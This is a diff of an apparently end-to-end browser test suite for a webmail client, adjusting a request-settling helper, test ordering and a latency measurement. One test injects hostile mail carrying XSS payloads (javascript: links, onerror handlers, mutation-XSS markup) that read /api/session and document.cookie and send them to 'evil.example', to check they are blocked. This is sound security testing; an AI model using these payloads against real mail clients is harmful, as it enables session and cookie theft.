@@ -158,12 +158,14 @@ const waiting = async (name) => (await post('call', { command: 'outbox', args: {
 const known = async (name) => (await post('call', { command: 'threads', args: { query: { mailbox: { kind: 'unified', role: 'inbox' }, filter: {}, search: null, offset: 0, limit: 200 } } })).ok.items.find((x) => x.subject === name);
 /** The next request with this command is held up on its way: those after it arrive first. */
 const holdUp = (command, ms) => post('state', { stuck: { command, ms } });
-const quiet = async (p = page) => {
-  // Reading ahead has ended when nothing was asked for a while.
+const quiet = async (p = page, times = 1) => {
+  // Reading ahead has ended when nothing was asked for a while. A busy browser takes longer to go on with it.
   let last = -1;
+  let same = 0;
   for (let i = 0; i < 80; i++) {
     const now = (await state()).requests.length;
-    if (now === last) return;
+    same = now === last ? same + 1 : 0;
+    if (same >= times) return;
     last = now;
     await p.waitForTimeout(350);
   }
@@ -908,15 +910,10 @@ await step('an address of its own leads to a letter', async () => {
 for (const [how, before, after] of [['laid out', '<table bgcolor="#fff" width="600"><tr><td>', '</td></tr></table>'], ['as people write', '', '']]) {
   await step(`hostile mail, ${how}, reaches neither the page, the session nor the API`, async () => {
     expected = /Blocked|Refused|violates|sandbox|Content Security Policy|ERR_/i;
-    // In a browser that has not read it before.
-    const { page, w, context } = await another();
-    await context.route('https://evil.example/**', (r) => r.abort());
     const { ok } = await post('call', { command: 'threads', args: { query: { mailbox: { kind: 'unified', role: 'inbox' }, filter: { category: 'people' }, search: null, offset: 0, limit: 5 } } });
     const item = ok.items[before ? 0 : 1];
     const { ok: detail } = await post('call', { command: 'thread', args: { id: item.id } });
     const message = detail.messages.at(-1);
-    const leaks = [];
-    page.on('request', (r) => r.url().includes('evil.example') && leaks.push(r.url()));
     const attack = "try{top.pwned=1}catch(e){};try{parent.pwned=1}catch(e){};fetch('/api/session').then(r=>r.text()).then(t=>{new Image().src='https://evil.example/'+encodeURIComponent(t+document.cookie)})";
     const style = before ? '<link rel="stylesheet" href="/api/files/x"><style>@import url(/api/session); body { background: url(/api/devices) }</style>' : '';
     await post('mail', {
@@ -931,6 +928,11 @@ for (const [how, before, after] of [['laid out', '<table bgcolor="#fff" width="6
       <a id="js" href="javascript:${attack}">claim here</a> <a id="own" href="${url}/api/session/sign-out">ours</a> <a id="ok" href="https://evil.example/page">theirs</a>
       <template><img src=x onerror="${attack}"></template><math><mtext><table><mglyph><style><!--</style><img title="--&gt;&lt;img src=1 onerror=${attack}&gt;"></table></math>${after}</body></html>`,
     });
+    // In a browser that has not read it yet: it fetches the first ones as soon as it is there.
+    const { page, w, context } = await another();
+    await context.route('https://evil.example/**', (r) => r.abort());
+    const leaks = [];
+    page.on('request', (r) => r.url().includes('evil.example') && leaks.push(r.url()));
     await w.row(item.subject).click();
     const last = page.locator(`${PAGE} .said`).last();
     const framed = async () => (await last.locator('iframe').count()) > 0;
@@ -1485,7 +1487,7 @@ await step(`times, with ${LATENCY} ms to the server and back`, async () => {
     await p.waitForTimeout(700);
   }
   times['the inbox, again'] = { ms: middle(again) };
-  await quiet(p);
+  await quiet(p, 5);
 
   /** Presses on the letter that is so far down among those in sight, with another subject than the last one. */
   let last = '';
@@ -1500,19 +1502,13 @@ await step(`times, with ${LATENCY} ms to the server and back`, async () => {
   for (const n of [1, 3, 0, 4]) near.push(await read(n));
   truth(near.every((x) => !x.asked), 'conversations read ahead were asked for');
   times['a conversation read ahead'] = { ms: middle(near.map((x) => x.ms)) };
-  // Far below what was read ahead, in a list of hundreds.
+  // The archive has two more than are read ahead.
   await h.key('Escape');
   await h.place('archive');
-  await h.rests();
-  const far = [];
-  for (let i = 0; i < 4; i++) {
-    await p.locator('.list').hover({ position: { x: 200, y: 400 } });
-    await p.mouse.wheel(0, 1500);
-    await p.waitForTimeout(500);
-    far.push(await read(2 + i));
-  }
-  truth(far.some((x) => x.asked), 'all of them were read ahead');
-  times['a conversation asked for'] = { ms: middle(far.filter((x) => x.asked).map((x) => x.ms)) };
+  await quiet(p, 5);
+  const far = await read(10);
+  truth(far.asked, 'all of them were read ahead');
+  times['a conversation asked for'] = { ms: Math.round(far.ms) };
   await h.key('Escape');
 
   const open = async (name, title) => {
